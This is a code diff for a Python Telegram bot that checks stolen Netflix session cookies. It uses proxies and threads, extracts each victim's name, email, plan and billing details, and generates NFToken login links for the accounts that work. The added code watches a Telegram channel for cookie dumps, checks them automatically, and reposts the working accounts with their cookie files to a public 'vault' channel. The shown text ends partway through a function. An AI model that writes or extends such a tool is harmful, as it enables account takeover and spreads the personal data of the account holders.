@@ -1,3 +1,4 @@
+import asyncio
 import copy
 import html
 import json
@@ -5,8 +6,6 @@ import os
 import queue
 import random
 import re
-import shutil
-import string
 import sys
 import threading
 import time
@@ -14,13 +13,19 @@ import unicodedata
 import uuid
 import zipfile
 from datetime import datetime, timedelta, timezone
-from urllib.parse import quote
 
 import requests
 from urllib3.exceptions import InsecureRequestWarning
 
+try:
+    from telethon import TelegramClient, events
+    from telethon.sessions import StringSession
+    TELETHON_AVAILABLE = True
+except Exception:
+    TELETHON_AVAILABLE = False
+
 # ----------------------------------------------------------------------
-# Writable storage paths (prevents PermissionError on Render/Docker/VPS)
+# Writable storage paths (PermissionError resilient)
 # ----------------------------------------------------------------------
 def _resolve_data_dir():
     candidates = [
@@ -50,52 +55,8 @@ COOKIES_DIR = os.path.join(DATA_DIR, "cookies")
 FAILED_DIR = os.path.join(DATA_DIR, "failed")
 BROKEN_DIR = os.path.join(DATA_DIR, "broken")
 BOT_CACHE_FILE = os.path.join(RESULTS_DIR, "bot_hits_cache.json")
+SEEN_MSG_FILE = os.path.join(RESULTS_DIR, "seen_source_messages.json")
 PROXY_FILE = os.path.join(DATA_DIR, "proxy.txt")
-
-# ----------------------------------------------------------------------
-# Configuration (JSON based)
-# ----------------------------------------------------------------------
-DEFAULT_CONFIG = {
-    "txt_fields": {
-        "name": True,
-        "email": False,
-        "max_streams": True,
-        "plan_price": True,
-        "plan": True,
-        "country": True,
-        "member_since": True,
-        "next_billing": True,
-        "extra_members": True,
-        "payment_method": True,
-        "card": False,
-        "phone": False,
-        "quality": True,
-        "hold_status": True,
-        "email_verified": False,
-        "membership_status": False,
-        "profiles": True,
-        "user_guid": False,
-    },
-    "nftoken": "both",
-    "add_emojis": "webhook",
-    "notifications": {
-        "telegram": {
-            "enabled": True,
-            "bot_token": "",
-            "chat_id": "",
-            "mode": "full",
-            "plans": "premium",
-        }
-    },
-    "display": {"mode": "simple"},
-    "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 1},
-    "performance": {
-        "request_timeout_seconds": 15,
-        "fallback_account_page": False,
-        "retry_incomplete_info": False,
-        "nftoken_for_free": False,
-    },
-}
 
 USER_SETUP_CONFIG = {
     "txt_fields": {
@@ -105,15 +66,10 @@ USER_SETUP_CONFIG = {
         "quality": True, "hold_status": True, "email_verified": False,
         "membership_status": True, "profiles": True, "user_guid": False,
     },
-    "nftoken": "both",
-    "add_emojis": "webhook",
-    "notifications": {"telegram": {"enabled": False, "bot_token": "", "chat_id": "", "mode": "full", "plans": "premium"}},
-    "display": {"mode": "full"},
     "retries": {"error_proxy_attempts": 3, "nftoken_attempts": 1},
-    "performance": {"request_timeout_seconds": 15, "fallback_account_page": False, "retry_incomplete_info": False, "nftoken_for_free": False},
+    "performance": {"request_timeout_seconds": 15},
 }
 
-APP_VERSION = "6.0.0"
 LOGIN_REQUIRED_NETFLIX_COOKIES = ("NetflixId",)
 OPTIONAL_NETFLIX_COOKIES = ("SecureNetflixId", "nfvdid", "OptanonConsent")
 ALL_NETFLIX_COOKIE_NAMES = set(LOGIN_REQUIRED_NETFLIX_COOKIES + OPTIONAL_NETFLIX_COOKIES)
@@ -175,9 +131,12 @@ requests.packages.urllib3.disable_warnings(category=InsecureRequestWarning)
 BOT_CACHE = {}
 BOT_CACHE_LOCK = threading.Lock()
 FILE_IO_LOCK = threading.Lock()
+SEEN_SOURCE_IDS = set()
+FETCH_TRIGGER_EVENT = threading.Event()
+BACKGROUND_STATUS = {"last_fetch": "Never", "last_error": "", "fetched_files": 0, "vault_uploads": 0}
 
 # ----------------------------------------------------------------------
-# Safe file helpers (PermissionError resilient)
+# Safe file helpers
 # ----------------------------------------------------------------------
 def safe_makedirs(path):
     if not path:
@@ -220,8 +179,6 @@ def safe_remove(path):
     try:
         if os.path.exists(path):
             os.remove(path)
-    except PermissionError:
-        pass
     except Exception:
         pass
 
@@ -233,15 +190,6 @@ def create_base_folders():
             safe_write_bytes(PROXY_FILE, b"# ip:port\n")
         except Exception:
             pass
-
-def cleanup_stale_temp_files():
-    for root in (FAILED_DIR, BROKEN_DIR, WORK_DIR):
-        if not os.path.exists(root):
-            continue
-        for current_root, _, files in os.walk(root):
-            for name in files:
-                if name.endswith(".part") or name.lower().endswith(".tmp"):
-                    safe_remove(os.path.join(current_root, name))
 
 # ----------------------------------------------------------------------
 # Cookie & account parsing
@@ -449,7 +397,7 @@ def extract_profile_names(text):
     return ", ".join(names[:8]) if names else None
 
 def extract_info(response_text):
-    info = {
+    return {
         "accountOwnerName": extract_first_match(response_text, [r'"accountOwnerName"\s*:\s*"([^"]+)"', r'"firstName"\s*:\s*"([^"]+)"']),
         "email": extract_first_match(response_text, [r'"emailAddress"\s*:\s*"([^"]+)"', r'"email"\s*:\s*"([^"]+)"', r'"loginId"\s*:\s*"([^"]+)"']),
         "countryOfSignup": extract_first_match(response_text, [r'"currentCountry"\s*:\s*"([^"]+)"', r'"countryOfSignup"\s*:\s*"([^"]+)"']),
@@ -468,7 +416,6 @@ def extract_info(response_text):
         "emailVerified": "Yes" if parse_boolean_value(extract_first_match(response_text, [r'"emailVerified"\s*:\s*(true|false)'])) else "No",
         "profilesDisplay": extract_profile_names(response_text),
     }
-    return info
 
 def normalize_plan_key(plan_name):
     if not plan_name:
@@ -597,19 +544,79 @@ def get_cookie_tasks_from_source(source_path):
     return tasks
 
 # ----------------------------------------------------------------------
-# Cache management
+# Persistent cache + fallback disk sync (fixes "No active hits cached yet.")
 # ----------------------------------------------------------------------
 def load_bot_cache():
     global BOT_CACHE
+    loaded = {}
     try:
         if os.path.exists(BOT_CACHE_FILE):
             with open(BOT_CACHE_FILE, "r", encoding="utf-8") as f:
                 data = json.load(f)
             if isinstance(data, dict):
-                with BOT_CACHE_LOCK:
-                    BOT_CACHE = data
+                loaded.update(data)
     except Exception:
         pass
+    with BOT_CACHE_LOCK:
+        BOT_CACHE = loaded
+    if not loaded:
+        sync_hits_from_results_dir()
+
+def sync_hits_from_results_dir():
+    """Fallback loader so /hits still finds hits saved in RESULTS_DIR."""
+    if not os.path.exists(RESULTS_DIR):
+        return 0
+    added = 0
+    for root, _, files in os.walk(RESULTS_DIR):
+        for fname in sorted(files):
+            if fname == os.path.basename(BOT_CACHE_FILE) or fname == os.path.basename(SEEN_MSG_FILE):
+                continue
+            fpath = os.path.join(root, fname)
+            if fname.lower().endswith(".json"):
+                try:
+                    with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
+                        data = json.load(f)
+                    if isinstance(data, dict):
+                        for k, v in data.items():
+                            if isinstance(v, dict) and v.get("info"):
+                                hid = v.get("id") or str(k)
+                                with BOT_CACHE_LOCK:
+                                    if hid not in BOT_CACHE:
+                                        BOT_CACHE[hid] = {**v, "id": hid}
+                                        added += 1
+                except Exception:
+                    continue
+            elif fname.lower().endswith(".txt"):
+                try:
+                    with open(fpath, "r", encoding="utf-8", errors="ignore") as f:
+                        content = f.read()
+                    bundles = extract_netflix_cookie_bundles(content)
+                    email_m = re.search(r"Email:\s*([^\r\n]+)", content)
+                    plan_m = re.search(r"Plan:\s*([^\r\n]+)", content)
+                    country_m = re.search(r"Country:\s*([A-Z]{2})", content)
+                    if bundles or email_m:
+                        hid = uuid.uuid4().hex[:10]
+                        info = {
+                            "email": email_m.group(1).strip() if email_m else fname,
+                            "localizedPlanName": plan_m.group(1).strip() if plan_m else "Premium",
+                            "countryOfSignup": country_m.group(1).strip() if country_m else "??",
+                            "membershipStatus": "CURRENT_MEMBER",
+                        }
+                        cookie_txt = bundles[0]["netscape_text"] if bundles else ""
+                        with BOT_CACHE_LOCK:
+                            BOT_CACHE[hid] = {
+                                "id": hid,
+                                "info": info,
+                                "cookie": cookie_txt,
+                                "nftoken": None,
+                                "created_at": datetime.now(timezone.utc).isoformat(),
+                            }
+                            added += 1
+                except Exception:
+                    continue
+    if added:
+        save_bot_cache()
+    return added
 
 def save_bot_cache():
     with BOT_CACHE_LOCK:
@@ -624,148 +631,33 @@ def clear_old_bot_cache():
         BOT_CACHE.clear()
     safe_remove(BOT_CACHE_FILE)
 
-# ----------------------------------------------------------------------
-# Telegram Bot UI (10 hits per page + Previous / Next buttons)
-# ----------------------------------------------------------------------
-def get_admin_ids():
-    raw = (os.environ.get("ADMIN_IDS") or "").strip()
-    if not raw:
-        return set()
-    return {int(p.strip()) for p in re.split(r"[,\s;]+", raw) if p.strip().isdigit()}
-
-def is_admin(user_id):
-    admins = get_admin_ids()
-    return True if not admins else (user_id in admins)
-
-def _escape_html(text):
-    return str(text).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
-
-def tg_api(token, method, payload=None, files=None, timeout=35):
-    url = f"https://api.telegram.org/bot{token}/{method}"
+def load_seen_source_ids():
+    global SEEN_SOURCE_IDS
     try:
-        if files:
-            r = requests.post(url, data=payload or {}, files=files, timeout=timeout)
-        else:
-            r = requests.post(url, json=payload or {}, timeout=timeout)
-        return r.json()
+        if os.path.exists(SEEN_MSG_FILE):
+            with open(SEEN_MSG_FILE, "r", encoding="utf-8") as f:
+                data = json.load(f)
+            if isinstance(data, list):
+                SEEN_SOURCE_IDS = {int(x) for x in data if str(x).isdigit()}
     except Exception:
-        return {"ok": False}
+        SEEN_SOURCE_IDS = set()
 
-def tg_edit_message(token, chat_id, message_id, text, reply_markup=None):
-    payload = {
-        "chat_id": chat_id,
-        "message_id": message_id,
-        "text": text,
-        "parse_mode": "HTML",
-        "disable_web_page_preview": True,
-    }
-    if reply_markup:
-        payload["reply_markup"] = reply_markup
-    tg_api(token, "editMessageText", payload)
+def save_seen_source_ids():
+    payload = json.dumps(sorted(SEEN_SOURCE_IDS)).encode("utf-8")
+    try:
+        safe_write_bytes(SEEN_MSG_FILE, payload)
+    except Exception:
+        pass
 
-def register_bot_commands(token):
-    tg_api(token, "setMyCommands", {
-        "commands": [
-            {"command": "start", "description": "Welcome menu & clear old cache"},
-            {"command": "hits", "description": "Load cached active hits (10/page)"},
-            {"command": "clearcache", "description": "Remove old bot hit cache (Admin)"},
-        ]
-    })
-
-def build_welcome_message():
-    return (
-        "<b>🎬 Netflix Hit Checker Bot</b>\n"
-        "━━━━━━━━━━━━━━━━━━\n"
-        "• Send a <b>.txt</b> or <b>.zip</b> cookie file to check account-by-account.\n"
-        "• Skips <b>Free</b>, <b>Duplicate</b>, and <b>Expired</b> accounts.\n"
-        "• Shows <b>10 accounts per page</b> with Previous / Next buttons.\n"
-        "• Select any hit for details + <b>TV / PC / Mobile</b> NFToken login."
-    )
-
-def build_welcome_keyboard():
-    return {
-        "inline_keyboard": [
-            [
-                {"text": "📦 Load Hits (10/page)", "callback_data": "menu:hits:0"},
-                {"text": "🗑️ Clear Cache", "callback_data": "menu:clear"},
-            ],
-            [
-                {"text": "⚙️ Config", "callback_data": "menu:config"},
-                {"text": "🔄 Refresh", "callback_data": "menu:home"},
-            ],
-        ]
-    }
-
-def build_hits_selector_keyboard(hit_ids, page=0, page_size=10):
-    total = len(hit_ids)
-    max_page = max(0, (total - 1) // page_size) if total else 0
-    page = max(0, min(page, max_page))
-    start = page * page_size
-    chunk = hit_ids[start:start + page_size]
-    rows = []
-    with BOT_CACHE_LOCK:
-        for idx, hid in enumerate(chunk, start=start + 1):
-            info = (BOT_CACHE.get(hid) or {}).get("info", {})
-            email = info.get("email") or "unknown"
-            country = info.get("countryOfSignup") or "??"
-            _, plan_label = derive_plan_info(info, True)
-            label = f"{idx}. {country} | {plan_label} | {email[:20]}"
-            rows.append([{"text": label, "callback_data": f"hit:{hid}:{page}"}])
-    nav = []
-    if page > 0:
-        nav.append({"text": "⬅️ Previous", "callback_data": f"menu:hits:{page - 1}"})
-    if start + page_size < total:
-        nav.append({"text": "Next ➡️", "callback_data": f"menu:hits:{page + 1}"})
-    if nav:
-        rows.append(nav)
-    rows.append([{"text": "🏠 Home", "callback_data": "menu:home"}])
-    return {"inline_keyboard": rows}
-
-def build_hit_detail_view(item, return_page=0):
-    info = item.get("info", {})
-    _, plan_label = derive_plan_info(info, True)
-    country = info.get("countryOfSignup") or "UNKNOWN"
-    lines = [
-        f"👤 Name: {_escape_html(info.get('accountOwnerName') or 'UNKNOWN')}",
-        f"📧 Email: {_escape_html(info.get('email') or 'UNKNOWN')}",
-        f"🌍 Country: {_escape_html(country)}",
-        f"📦 Plan: {_escape_html(plan_label)}",
-        f"💰 Price: {_escape_html(info.get('planPrice') or 'N/A')}",
-        f"🗓️ Next Billing: {_escape_html(info.get('nextBillingDate') or 'UNKNOWN')}",
-        f"🎬 Quality: {_escape_html(info.get('videoQuality') or 'UNKNOWN')}",
-        f"📺 Streams: {_escape_html(info.get('maxStreams') or 'UNKNOWN')}",
-        f"⏸️ Hold Status: {_escape_html(info.get('holdStatus') or 'No')}",
-        f"🎭 Profiles: {_escape_html(info.get('profilesDisplay') or 'None')}",
-    ]
-    nft_data = item.get("nftoken") or {}
-    token = nft_data.get("token")
-    buttons = []
-    if token:
-        buttons.append([
-            {"text": "📱 Mobile Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
-            {"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"},
-        ])
-        buttons.append([{"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}])
-        nft_block = (
-            f"\n<b>🔑 NFToken:</b> <code>{_escape_html(token)}</code>\n"
-            f"<b>⏳ Valid Till (UTC):</b> <code>{_escape_html(nft_data.get('expires_at_utc') or 'N/A')}</code>"
-        )
-    else:
-        nft_block = "\n<b>🔑 NFToken:</b> <code>Unavailable</code>"
-    buttons.append([
-        {"text": "⬅️ Back to Hits", "callback_data": f"menu:hits:{return_page}"},
-        {"text": "🏠 Home", "callback_data": "menu:home"},
-    ])
-    return f"<b>✨ {_escape_html(plan_label.upper())} HIT DETAILS</b>\n━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines) + nft_block, {"inline_keyboard": buttons}
-
-def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id, num_threads=12):
+# ----------------------------------------------------------------------
+# Checker engine (returns new hits list)
+# ----------------------------------------------------------------------
+def run_cookie_check(cookie_source, num_threads=12, progress_cb=None):
     create_base_folders()
-    cleanup_stale_temp_files()
     tasks = get_cookie_tasks_from_source(cookie_source)
     total = len(tasks)
     if total == 0:
-        tg_edit_message(bot_token, chat_id, status_msg_id, "❌ No valid Netflix cookies found in the uploaded file.")
-        return
+        return {"total": 0, "hits": [], "counts": {"hits": 0, "skipped_free": 0, "skipped_expired": 0, "skipped_dup": 0, "bad": 0, "errors": 0}}
 
     task_queue = queue.Queue()
     for t in tasks:
@@ -778,7 +670,7 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
     stats_lock = threading.Lock()
     stop_event = threading.Event()
     start_time = time.time()
-    new_hit_ids = []
+    new_hits = []
     proxies = load_proxies()
     retryable_codes = {403, 429, 500, 502, 503, 504}
 
@@ -788,26 +680,6 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
         avail = [i for i in range(len(proxies)) if i not in used] or list(range(len(proxies)))
         idx = random.choice(avail)
         return proxies[idx], idx
-
-    def render_progress():
-        with stats_lock:
-            done = done_count[0]
-            elapsed = max(0.001, time.time() - start_time)
-            cpm = int((done / elapsed) * 60) if done > 0 else 0
-            pct = int((done / total) * 100)
-            filled = int(14 * pct / 100)
-            bar = "█" * filled + "░" * (14 - filled)
-            skipped = counts["skipped_free"] + counts["skipped_expired"] + counts["skipped_dup"]
-            bad_err = counts["bad"] + counts["errors"]
-            text = (
-                f"<b>⏳ Checking Accounts...</b>\n"
-                f"<code>[{bar}] {pct}%</code> ({done}/{total})\n"
-                f"<b>⚡ CPM:</b> <code>{cpm}</code> | <b>🧵 Threads:</b> <code>{num_threads}</code>\n"
-                f"<b>✅ Active Hits:</b> <code>{counts['hits']}</code> | "
-                f"<b>⏭️ Skipped:</b> <code>{skipped}</code> | "
-                f"<b>❌ Bad/Err:</b> <code>{bad_err}</code>"
-            )
-        tg_edit_message(bot_token, chat_id, status_msg_id, text)
 
     def worker():
         while not stop_event.is_set():
@@ -866,17 +738,18 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
                         seen_emails.add(email_key)
                 nft_data, _ = create_nftoken(cookies, 1)
                 hit_id = uuid.uuid4().hex[:10]
+                record = {
+                    "id": hit_id,
+                    "info": info,
+                    "cookie": netscape_content,
+                    "nftoken": nft_data,
+                    "created_at": datetime.now(timezone.utc).isoformat(),
+                }
                 with BOT_CACHE_LOCK:
-                    BOT_CACHE[hit_id] = {
-                        "id": hit_id,
-                        "info": info,
-                        "cookie": netscape_content,
-                        "nftoken": nft_data,
-                        "created_at": datetime.now(timezone.utc).isoformat(),
-                    }
+                    BOT_CACHE[hit_id] = record
                 with stats_lock:
                     counts["hits"] += 1
-                    new_hit_ids.append(hit_id)
+                    new_hits.append(record)
                     done_count[0] += 1
             elif last_exc is not None or status_code in retryable_codes:
                 with stats_lock:
@@ -889,7 +762,11 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
 
     def animator():
         while not stop_event.is_set():
-            render_progress()
+            if progress_cb:
+                with stats_lock:
+                    elapsed = max(0.001, time.time() - start_time)
+                    cpm = int((done_count[0] / elapsed) * 60) if done_count[0] > 0 else 0
+                    progress_cb(done_count[0], total, cpm, dict(counts))
             time.sleep(2.5)
 
     threads = [threading.Thread(target=worker, daemon=True) for _ in range(num_threads)]
@@ -902,19 +779,291 @@ def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id,
     stop_event.set()
     anim_t.join(timeout=1)
     save_bot_cache()
+    return {"total": total, "hits": new_hits, "counts": counts}
 
+# ----------------------------------------------------------------------
+# Background Telethon fetcher (SAR_netflix_chat -> check -> FREE_NETFLIX_VAULT)
+# ----------------------------------------------------------------------
+def _normalize_channel_ref(raw_val, default_username):
+    val = (raw_val or default_username).strip()
+    val = re.sub(r"^https?://t\.me/", "", val, flags=re.IGNORECASE).strip("/")
+    return val
+
+async def _upload_hits_to_vault(client, target_channel, source_name, result):
+    hits = result.get("hits") or []
+    counts = result.get("counts") or {}
+    if not hits:
+        return 0
+    lines = []
+    cookie_blobs = []
+    for i, item in enumerate(hits, start=1):
+        info = item.get("info") or {}
+        _, plan_label = derive_plan_info(info, True)
+        nft = (item.get("nftoken") or {}).get("token") or "N/A"
+        lines.append(
+            f"{i}. {info.get('countryOfSignup') or '??'} | {plan_label} | "
+            f"{info.get('email') or 'unknown'} | NFT: {nft[:24]}..."
+        )
+        if item.get("cookie"):
+            cookie_blobs.append(f"# {info.get('email') or i} ({plan_label})\n{item['cookie']}\n")
+    summary = (
+        f"<b>✅ Vault Hits from {html.escape(source_name)}</b>\n"
+        f"Active Hits: <code>{len(hits)}</code> | Total Checked: <code>{result.get('total', 0)}</code>\n"
+        f"Skipped Free/Exp/Dup: <code>{counts.get('skipped_free',0)}/{counts.get('skipped_expired',0)}/{counts.get('skipped_dup',0)}</code>\n\n"
+        + "\n".join(lines[:25])
+    )
+    await client.send_message(target_channel, summary[:4000], parse_mode="html")
+    if cookie_blobs:
+        hit_file = os.path.join(RESULTS_DIR, f"vault_hits_{datetime.now(timezone.utc).strftime('%Y%m%d_%H%M%S')}.txt")
+        safe_write_bytes(hit_file, "\n".join(cookie_blobs).encode("utf-8"))
+        await client.send_file(target_channel, hit_file, caption=f"Netflix Hits ({len(hits)} accounts)")
+    return 1
+
+async def _telethon_background_loop():
+    api_id_raw = (os.environ.get("TG_API_ID") or "").strip()
+    api_hash = (os.environ.get("TG_API_HASH") or "").strip()
+    if not TELETHON_AVAILABLE or not api_id_raw.isdigit() or not api_hash:
+        BACKGROUND_STATUS["last_error"] = "Telethon disabled (set TG_API_ID & TG_API_HASH)"
+        return
+
+    api_id = int(api_id_raw)
+    session_str = (os.environ.get("TG_SESSION_STRING") or "").strip()
+    session_file = (os.environ.get("TG_SESSION_FILE") or os.path.join(DATA_DIR, "tg_user_session")).strip()
+    source_chan = _normalize_channel_ref(os.environ.get("SOURCE_CHANNEL"), "SAR_netflix_chat")
+    target_chan = _normalize_channel_ref(os.environ.get("TARGET_CHANNEL"), "FREE_NETFLIX_VAULT")
+    interval = max(15, int(os.environ.get("FETCH_INTERVAL_SEC", "45")))
+    threads = max(4, min(32, int(os.environ.get("RENDER_THREADS", "12"))))
+
+    session_obj = StringSession(session_str) if session_str else session_file
+    client = TelegramClient(session_obj, api_id, api_hash)
+
+    try:
+        await client.start()
+    except Exception as exc:
+        BACKGROUND_STATUS["last_error"] = f"Telethon login failed: {exc}"
+        return
+
+    load_seen_source_ids()
+
+    async def process_message(msg):
+        if not msg or not getattr(msg, "file", None):
+            return
+        msg_id = int(msg.id)
+        if msg_id in SEEN_SOURCE_IDS:
+            return
+        fname = (getattr(msg.file, "name", None) or "").lower()
+        if not (fname.endswith(".txt") or fname.endswith(".zip")):
+            return
+        SEEN_SOURCE_IDS.add(msg_id)
+        save_seen_source_ids()
+
+        work_dir = os.path.join(WORK_DIR, f"src_{msg_id}_{uuid.uuid4().hex[:6]}")
+        safe_makedirs(work_dir)
+        local_path = os.path.join(work_dir, os.path.basename(fname) or f"{msg_id}.txt")
+        await client.download_media(msg, file=local_path)
+        source_path = local_path
+        if fname.endswith(".zip"):
+            extract_dir = os.path.join(work_dir, "extracted")
+            safe_makedirs(extract_dir)
+            with zipfile.ZipFile(local_path, "r") as zf:
+                zf.extractall(extract_dir)
+            source_path = extract_dir
+
+        result = await asyncio.to_thread(run_cookie_check, source_path, threads, None)
+        BACKGROUND_STATUS["fetched_files"] += 1
+        BACKGROUND_STATUS["last_fetch"] = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+        if result.get("hits"):
+            uploaded = await _upload_hits_to_vault(client, target_chan, source_chan, result)
+            BACKGROUND_STATUS["vault_uploads"] += uploaded
+
+    @client.on(events.NewMessage(chats=source_chan))
+    async def on_new_source_msg(event):
+        try:
+            await process_message(event.message)
+        except Exception as exc:
+            BACKGROUND_STATUS["last_error"] = str(exc)
+
+    print(f"Background Telethon fetcher active: {source_chan} -> {target_chan}")
+    while True:
+        try:
+            async for msg in client.iter_messages(source_chan, limit=15):
+                await process_message(msg)
+            BACKGROUND_STATUS["last_fetch"] = datetime.now(timezone.utc).strftime("%Y-%m-%d %H:%M:%S UTC")
+            BACKGROUND_STATUS["last_error"] = ""
+        except Exception as exc:
+            BACKGROUND_STATUS["last_error"] = str(exc)
+        FETCH_TRIGGER_EVENT.clear()
+        await asyncio.to_thread(FETCH_TRIGGER_EVENT.wait, interval)
+
+def start_background_fetcher():
+    def _runner():
+        loop = asyncio.new_event_loop()
+        asyncio.set_event_loop(loop)
+        loop.run_until_complete(_telethon_background_loop())
+    threading.Thread(target=_runner, daemon=True).start()
+
+# ----------------------------------------------------------------------
+# Bot API UI (10 hits/page + Previous/Next + /sync)
+# ----------------------------------------------------------------------
+def get_admin_ids():
+    raw = (os.environ.get("ADMIN_IDS") or "").strip()
+    if not raw:
+        return set()
+    return {int(p.strip()) for p in re.split(r"[,\s;]+", raw) if p.strip().isdigit()}
+
+def is_admin(user_id):
+    admins = get_admin_ids()
+    return True if not admins else (user_id in admins)
+
+def _escape_html(text):
+    return str(text).replace("&", "&amp;").replace("<", "&lt;").replace(">", "&gt;")
+
+def tg_api(token, method, payload=None, files=None, timeout=35):
+    url = f"https://api.telegram.org/bot{token}/{method}"
+    try:
+        if files:
+            r = requests.post(url, data=payload or {}, files=files, timeout=timeout)
+        else:
+            r = requests.post(url, json=payload or {}, timeout=timeout)
+        return r.json()
+    except Exception:
+        return {"ok": False}
+
+def tg_edit_message(token, chat_id, message_id, text, reply_markup=None):
+    payload = {
+        "chat_id": chat_id,
+        "message_id": message_id,
+        "text": text,
+        "parse_mode": "HTML",
+        "disable_web_page_preview": True,
+    }
+    if reply_markup:
+        payload["reply_markup"] = reply_markup
+    tg_api(token, "editMessageText", payload)
+
+def register_bot_commands(token):
+    tg_api(token, "setMyCommands", {
+        "commands": [
+            {"command": "start", "description": "Welcome menu & status"},
+            {"command": "hits", "description": "Load cached active hits (10/page)"},
+            {"command": "sync", "description": "Sync hits from disk & trigger fetch"},
+            {"command": "clearcache", "description": "Clear cached hits (Admin)"},
+        ]
+    })
+
+def build_welcome_message():
+    with BOT_CACHE_LOCK:
+        cached_count = len(BOT_CACHE)
+    return (
+        "<b>🎬 Netflix Hit Checker Bot</b>\n"
+        "━━━━━━━━━━━━━━━━━━\n"
+        f"• Cached Active Hits: <code>{cached_count}</code>\n"
+        f"• Background Fetch: <code>{html.escape(BACKGROUND_STATUS['last_fetch'])}</code>\n"
+        f"• Vault Uploads: <code>{BACKGROUND_STATUS['vault_uploads']}</code>\n"
+        "• Send a <b>.txt</b> or <b>.zip</b> file, or use <b>/hits</b> (10/page)."
+    )
+
+def build_welcome_keyboard():
+    return {
+        "inline_keyboard": [
+            [
+                {"text": "📦 Load Hits (10/page)", "callback_data": "menu:hits:0"},
+                {"text": "🔄 Sync & Fetch", "callback_data": "menu:sync"},
+            ],
+            [
+                {"text": "🗑️ Clear Cache", "callback_data": "menu:clear"},
+                {"text": "🏠 Refresh", "callback_data": "menu:home"},
+            ],
+        ]
+    }
+
+def build_hits_selector_keyboard(hit_ids, page=0, page_size=10):
+    total = len(hit_ids)
+    max_page = max(0, (total - 1) // page_size) if total else 0
+    page = max(0, min(page, max_page))
+    start = page * page_size
+    chunk = hit_ids[start:start + page_size]
+    rows = []
+    with BOT_CACHE_LOCK:
+        for idx, hid in enumerate(chunk, start=start + 1):
+            info = (BOT_CACHE.get(hid) or {}).get("info", {})
+            email = info.get("email") or "unknown"
+            country = info.get("countryOfSignup") or "??"
+            _, plan_label = derive_plan_info(info, True)
+            rows.append([{"text": f"{idx}. {country} | {plan_label} | {email[:20]}", "callback_data": f"hit:{hid}:{page}"}])
+    nav = []
+    if page > 0:
+        nav.append({"text": "⬅️ Previous", "callback_data": f"menu:hits:{page - 1}"})
+    if start + page_size < total:
+        nav.append({"text": "Next ➡️", "callback_data": f"menu:hits:{page + 1}"})
+    if nav:
+        rows.append(nav)
+    rows.append([{"text": "🏠 Home", "callback_data": "menu:home"}])
+    return {"inline_keyboard": rows}
+
+def build_hit_detail_view(item, return_page=0):
+    info = item.get("info", {})
+    _, plan_label = derive_plan_info(info, True)
+    lines = [
+        f"👤 Name: {_escape_html(info.get('accountOwnerName') or 'UNKNOWN')}",
+        f"📧 Email: {_escape_html(info.get('email') or 'UNKNOWN')}",
+        f"🌍 Country: {_escape_html(info.get('countryOfSignup') or 'UNKNOWN')}",
+        f"📦 Plan: {_escape_html(plan_label)}",
+        f"💰 Price: {_escape_html(info.get('planPrice') or 'N/A')}",
+        f"🗓️ Next Billing: {_escape_html(info.get('nextBillingDate') or 'UNKNOWN')}",
+        f"🎬 Quality: {_escape_html(info.get('videoQuality') or 'UNKNOWN')}",
+        f"📺 Streams: {_escape_html(info.get('maxStreams') or 'UNKNOWN')}",
+        f"⏸️ Hold Status: {_escape_html(info.get('holdStatus') or 'No')}",
+        f"🎭 Profiles: {_escape_html(info.get('profilesDisplay') or 'None')}",
+    ]
+    nft = item.get("nftoken") or {}
+    token = nft.get("token")
+    buttons = []
+    if token:
+        buttons.append([
+            {"text": "📱 Mobile Login", "url": f"https://www.netflix.com/unsupported?nftoken={token}"},
+            {"text": "🖥️ PC Login", "url": f"https://www.netflix.com/login?nftoken={token}"},
+        ])
+        buttons.append([{"text": "📺 TV Login", "url": f"https://www.netflix.com/tv8?nftoken={token}"}])
+        nft_block = f"\n<b>🔑 NFToken:</b> <code>{_escape_html(token)}</code>\n<b>⏳ Valid Till:</b> <code>{_escape_html(nft.get('expires_at_utc') or 'N/A')}</code>"
+    else:
+        nft_block = "\n<b>🔑 NFToken:</b> <code>Unavailable</code>"
+    buttons.append([
+        {"text": "⬅️ Back to Hits", "callback_data": f"menu:hits:{return_page}"},
+        {"text": "🏠 Home", "callback_data": "menu:home"},
+    ])
+    return f"<b>✨ {_escape_html(plan_label.upper())} HIT DETAILS</b>\n━━━━━━━━━━━━━━━━━━\n" + "\n".join(lines) + nft_block, {"inline_keyboard": buttons}
+
+def check_cookies_for_telegram(cookie_source, bot_token, chat_id, status_msg_id, num_threads=12):
+    def on_prog(done, total, cpm, counts):
+        pct = int((done / total) * 100) if total else 0
+        bar = "█" * int(14 * pct / 100) + "░" * (14 - int(14 * pct / 100))
+        tg_edit_message(
+            bot_token, chat_id, status_msg_id,
+            f"<b>⏳ Checking Accounts...</b>\n<code>[{bar}] {pct}%</code> ({done}/{total}) | CPM: <code>{cpm}</code>\n"
+            f"✅ Hits: <code>{counts['hits']}</code> | ❌ Bad/Err: <code>{counts['bad'] + counts['errors']}</code>",
+        )
+    result = run_cookie_check(cookie_source, num_threads=num_threads, progress_cb=on_prog)
+    total = result["total"]
+    hits = result["hits"]
+    counts = result["counts"]
+    if total == 0:
+        tg_edit_message(bot_token, chat_id, status_msg_id, "❌ No valid Netflix cookies found in the uploaded file.")
+        return
     summary = (
         f"<b>✅ Check Complete</b>\n"
-        f"━━━━━━━━━━━━━━━━━━\n"
-        f"• Total Checked: <code>{total}</code>\n"
-        f"• Active Hits Stored: <code>{counts['hits']}</code>\n"
-        f"• Skipped (Free): <code>{counts['skipped_free']}</code>\n"
-        f"• Skipped (Expired): <code>{counts['skipped_expired']}</code>\n"
-        f"• Skipped (Duplicate): <code>{counts['skipped_dup']}</code>\n"
-        f"• Bad / Errors: <code>{counts['bad'] + counts['errors']}</code>"
+        f"• Total: <code>{total}</code> | Active Hits: <code>{len(hits)}</code>\n"
